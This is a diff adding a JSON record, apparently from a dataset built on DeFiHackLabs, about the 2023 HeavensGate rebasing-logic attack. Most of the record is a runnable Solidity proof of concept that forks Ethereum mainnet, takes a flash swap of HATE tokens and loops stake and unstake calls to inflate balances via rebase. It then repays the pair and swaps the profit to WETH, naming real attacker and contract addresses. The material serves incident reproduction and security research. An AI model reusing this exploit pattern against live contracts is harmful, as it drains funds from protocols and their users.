@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230905_heavensgate",
+  "slug": "heavensgate_rebasinglogicis",
+  "vuln_type": "Rebasing logic issue",
+  "protocol_name": "HeavensGate",
+  "attack_date": "2023-09-05",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "HeavensGate - Rebasing logic issue - Lost: ~$8ETH - Lost: ~$8ETH",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~8ETH\n// Attacker : https://etherscan.io/address/0x6ce9fa08f139f5e48bc607845e57efe9aa34c9f6\n// Attack Contract : https://etherscan.io/address/0x8faa53a742fc732b04db4090a21e955fe5c230be\n// Attack Contract : https://etherscan.io/address/0x38702e5c98ba4ad4b786d5a075a5c74694cd616d\n// Attack Tx : https://etherscan.io/tx/0xe28ca1f43036f4768776805fb50906f8172f75eba3bf1d9866bcd64361fda834\n// Attack Tx : https://etherscan.io/tx/0x8e1b0ab098c4cc5f632e00b0842b5f825bbd15ded796d4a59880bb724f6c5372\n\n// @Analysis\n// Twitter Guy : https://twitter.com/hexagate_/status/1699003711937216905\n\ninterface Staking {\n    function stake(address _to, uint256 _amount) external;\n\n    function unstake(address _to, uint256 _amount, bool _rebase) external;\n\n    function rebase() external;\n}\n\ninterface IsHATE is IERC20 {\n    function rebase(uint256 amount_, uint256 epoch_) external returns (uint256);\n\n    function circulatingSupply() external view returns (uint256);\n}\n\ncontract ContractTest is Test {\n    IERC20 HATE = IERC20(0x7b768470590B8A0d28fC714d0A70754d556D14eD);\n    IWETH WETH = IWETH(payable(address(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2)));\n    Uni_Pair_V2 HATE_ETH_Pair = Uni_Pair_V2(0x738dab4AF8D21b7aafb73545D79D3B4831eE79dA);\n    Uni_Router_V2 uniRouter = Uni_Router_V2(0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D);\n    Staking HATEStaking = Staking(0x8EBd6c7D2B79CA4Dc5FBdEc239a8Bb0F214212b8);\n    IsHATE sHATE = IsHATE(0xf829d7014Db17D6DCe448bE958c7e4983cdb1F77);\n    uint256 flashAmount;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\");\n        vm.label(address(HATE), \"HATE\");\n        vm.label(address(WETH), \"WETH\");\n        vm.label(address(HATE_ETH_Pair), \"Uniswap HATE\");\n        vm.label(address(HATEStaking), \"HATEStaking\");\n        vm.label(address(sHATE), \"sHATE\");\n    }\n\n    function testExploit1() external {\n        vm.rollFork(18_069_528 - 1);\n        approveAll();\n        console.log(\"Before Start: %d ETH\", WETH.balanceOf(address(this)));\n        flashAmount = HATE.balanceOf(address(HATE_ETH_Pair)) * 9 / 10;\n        HATE_ETH_Pair.swap(flashAmount, 0, address(this), hex\"03\");\n\n        address[] memory path = new address[](2);\n        (path[0], path[1]) = (address(HATE), address(WETH));\n        uniRouter.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            HATE.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n        emit log_named_decimal_uint(\"WETH balance after swap\", WETH.balanceOf(address(this)), WETH.decimals());\n    }\n\n    function testExploit2() external {\n        vm.rollFork(18_071_199 - 1);\n        approveAll();\n        console.log(\"Before Start: %d ETH\", WETH.balanceOf(address(this)));\n        flashAmount = HATE.balanceOf(address(HATE_ETH_Pair)) * 7 / 10;\n        HATE_ETH_Pair.swap(flashAmount, 0, address(this), hex\"1e\");\n\n        address[] memory path = new address[](2);\n        (path[0], path[1]) = (address(HATE), address(WETH));\n        uniRouter.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            HATE.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n        emit log_named_decimal_uint(\"WETH balance after swap\", WETH.balanceOf(address(this)), WETH.decimals());\n    }\n\n    function uniswapV2Call(address, /*sender*/ uint256 amount0, uint256, /*amount1*/ bytes calldata data) external {\n        uint256 i = 0;\n        while (i < uint8(data[0])) {\n            uint256 balanceAttacker = HATE.balanceOf(address(this));\n            HATEStaking.stake(address(this), balanceAttacker);\n            uint256 sTokenBalance = sHATE.balanceOf(address(this));\n            HATEStaking.unstake(address(this), sTokenBalance, true);\n            i += 1;\n        }\n        HATE.transfer(address(HATE_ETH_Pair), uint256(amount0 * 1000 / 997) + 1);\n    }\n\n    function approveAll() internal {\n        HATE.approve(address(HATEStaking), type(uint256).max);\n        HATE.approve(address(uniRouter), type(uint256).max);\n        sHATE.approve(address(HATEStaking), type(uint256).max);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-09/HeavensGate_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$8ETH"
+  }
+}
